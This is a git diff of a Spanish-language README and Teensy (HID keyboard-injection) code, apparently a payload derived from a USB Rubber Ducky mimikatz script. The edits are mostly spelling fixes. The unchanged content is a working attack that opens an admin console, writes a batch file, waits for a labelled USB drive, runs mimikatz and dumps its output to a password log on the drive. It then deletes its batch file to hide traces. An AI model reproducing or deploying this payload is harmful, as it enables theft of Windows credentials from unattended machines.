@@ -1,19 +1,20 @@
-## ¿Que hace?
+## ¿Qué hace?
 1. Ejecuta una consola de comandos como administrador
 1. Espera a que la USB sea insertada
-1. Ejecuta mimikatz basandose en la arquitectura del sistema.
-1. Guarda el log con la información en en la USB.
+1. Ejecuta mimikatz basándose en la arquitectura del sistema.
+1. Guarda el log con la información en la USB.
 
 ##Requisitos
-* USB con la version de mimikatz para 32 y 64 bits, descargar [aquí](http://blog.gentilkiwi.com/mimikatz).
-* Los ejecutables deben llamarse "mimikatz64.exe" y "mimikatz32.exe" y deben estar en la carpeta raiz de la USB.
+* USB con la versión de mimikatz para 32 y 64 bits, descargar [aquí](http://blog.gentilkiwi.com/mimikatz).
+* Los ejecutables deben llamarse "mimikatz64.exe" y "mimikatz32.exe" y deben estar en la carpeta raíz de la USB.
 
 ##Uso
 1. Poner el código en la función payload al final de la [plantilla base](https://github.com/H3LL0WORLD/TeensyPayloads).
 1. Editar el valor de la variable 'USB_LABEL' con el nombre de la USB.
 1. Compilar y ejecutar
 
-##Creditos
+##Créditos
+* Plantilla Base: [H3LL0WORLD](https://www.facebook.com/HolaMundo.YT/)
 * Basado en la [versión](https://github.com/hak5darren/USB-Rubber-Ducky/wiki/Payload---mimikatz-payload) para la USB Rubber Ducky
 * Mejoras y versión para la Teensy 3.2 por [H3LLOW0RLD](https://www.facebook.com/HolaMundo.YT/)
 
@@ -21,7 +22,7 @@
 // Etiqueta USB
 #define USB_LABEL "HELLOWORLD"
 /*
- * La USB debe tener en la carpeta raiz la version de mimikatz para 32 y 64 bits
+ * La USB debe tener en la carpeta raíz la versión de mimikatz para 32 y 64 bits
  * Sus nombres deben ser "mimikatz64.exe" y "mimikatz32.exe"
 */
 
@@ -59,19 +60,19 @@ Escribir("copy con Esperar.bat");
 // Detectar arquitectura del sistema
 Escribir("For /F \"tokens=1\" %%a in ('wmic OS get OSArchitecture ^| find \"bits\"') do (set OS=%%a)");
 Escribir(":WHILE");
-// Detectar letra de USB basandose en la etiqueta o nombre
+// Detectar letra de USB basándose en la etiqueta o nombre
 Escribir("for /f \"tokens=3 delims= \" %%A in ('ECHO list volume ^| diskpart ^| findstr \""USB_LABEL"\"') do (set USBDrive=%%A:)");
 // Si no se ha detectado la USB esperar 3 segundos antes de volver a revisar
 Escribir("if [%USBDrive%] EQU [] (");
 Escribir("TIMEOUT /T 3");
-// Si se detecta la usb y si existe la version de mimikatz adecuada iniciar mimikatz
+// Si se detecta la USB y si existe la versión de mimikatz adecuada iniciar mimikatz
 Escribir("GOTO :WHILE ) else if exist %USBDrive%\\mimikatz%OS%.exe (");
 Escribir("GOTO :BREAK) ELSE (");
 Escribir("TIMEOUT /t 3");
 Escribir("SET USBDrive=");
 Escribir("GOTO :WHILE)");
 Escribir(":BREAK");    
-// Iniciar mimikatz y redireccionar la salida a un log en la USB
+// Iniciar mimikatz y re direccionar la salida a un log en la USB
 Escribir("%USBDrive%\\mimikatz%OS%.exe > %USBDrive%\\logContraseñas.txt");
 // Terminar de escribir el Bat
 CTRL(C);
@@ -91,7 +92,7 @@ delay(ds);
 Escribir("del /Q Esperar.bat");
 Escribir("exit");
 
-// Restaura ventanas minimizadas
+// Restaurar ventanas minimizadas
 delay(ds);
 GUI_SHIFT(M);
 
